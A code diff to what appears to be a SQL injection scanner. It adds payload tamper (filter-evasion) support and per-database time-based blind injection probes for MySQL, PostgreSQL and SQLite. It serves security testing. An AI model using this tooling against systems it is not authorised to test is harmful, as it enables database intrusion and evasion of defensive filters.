@@ -5,6 +5,7 @@ import statistics
 import time
 
 from .context import contexts_for
+from .tamper import Tamper
 from .injector import unpack
 from .log import get_logger
 from .utils import similarity
@@ -12,7 +13,8 @@ from .utils import similarity
 
 class Detector:
     def __init__(self, engine, injector, baseline_text, debug=False,
-                 baseline_samples=None, baseline_status=200):
+                 baseline_samples=None, baseline_status=200,
+                 tamper_strategy=None):
         self.engine = engine
         self.injector = injector
         self.baseline = baseline_text
@@ -20,6 +22,9 @@ class Detector:
         self.context = None          # InjectionContext that worked
         self.debug = debug
         self.baseline_status = baseline_status
+        self.tamper_strategy = tamper_strategy
+        self.detected_dbms = None
+        self._tamper = Tamper() if tamper_strategy else None
         samples = baseline_samples or [baseline_text]
         # How much the page changes between plain loads (dynamic noise).
         sims = [similarity(samples[i], samples[j])
@@ -32,6 +37,14 @@ class Detector:
         get_logger("sqlifrog.detector", debug=self.debug).debug(msg)
 
     async def _send_payload(self, param, payload, where):
+        if self._tamper and self.tamper_strategy:
+            try:
+                if hasattr(self._tamper, 'apply'):
+                    payload = self._tamper.apply(payload, self.tamper_strategy)
+                elif hasattr(self._tamper, self.tamper_strategy):
+                    payload = getattr(self._tamper, self.tamper_strategy)(payload)
+            except Exception:
+                pass
         url, data, headers = unpack(self.injector.inject(param, payload, where))
         safe = {k: "***" for k in data} if isinstance(data, dict) else data
         self._dbg(f"sending: url={url} data={safe}")
@@ -75,27 +88,40 @@ class Detector:
         await self._send_payload(param, payload, where)
         return time.monotonic() - t0
 
-    async def detect_time(self, param: str, where: str, sleep_sec: int = 3) -> bool:
+    async def detect_time(self, param: str, where: str,
+                          sleep_sec: int = 3, dbms: str = None) -> bool:
+        from .config import DBMS_PAYLOADS
         if not self.baseline:
             return False
         original = self._original(param, where)
-        # Baseline latency: plain original value, twice, median.
         base_times = [await self._timed(param, where, original) for _ in range(2)]
         base = statistics.median(base_times)
         self._dbg(f"baseline latency median={base:.2f}s")
-        for ctx in contexts_for(original):
-            payload = ctx.condition(original, f"SLEEP({sleep_sec})")
-            times = [await self._timed(param, where, payload) for _ in range(2)]
-            med = statistics.median(times)
-            self._dbg(f"[{ctx.name}] sleep latency median={med:.2f}s")
-            if med > base + sleep_sec - 0.5:
-                self.technique, self.context = "time", ctx
-                return True
-            # A context that does not sleep at all will not start sleeping;
-            # but a syntax error is fast too, so keep trying other contexts
-            # only while responses stay near baseline speed.
-            if med > base + 1.0:
-                break
+        order = [dbms] if dbms else ["MySQL", "PostgreSQL", "SQLite", "MSSQL"]
+        for dbms_name in order:
+            if dbms_name not in DBMS_PAYLOADS:
+                continue
+            if_tpl = DBMS_PAYLOADS[dbms_name].get("if", "")
+            if not if_tpl:
+                continue
+            for ctx in contexts_for(original):
+                try:
+                    if dbms_name in ("MySQL", "PostgreSQL"):
+                        expr = if_tpl.format("1=1", sleep_sec)
+                    elif dbms_name == "SQLite":
+                        expr = if_tpl.format("1=1")
+                    else:
+                        continue
+                    payload = ctx.condition(original, expr)
+                except (KeyError, IndexError, ValueError):
+                    continue
+                times = [await self._timed(param, where, payload) for _ in range(2)]
+                med = statistics.median(times)
+                self._dbg(f"[{ctx.name}/{dbms_name}] sleep median={med:.2f}s")
+                if med > base + sleep_sec - 0.5:
+                    self.technique, self.context = "time", ctx
+                    self.detected_dbms = dbms_name
+                    return True
         return False
 
     async def detect_error(self, param: str, where: str) -> bool:
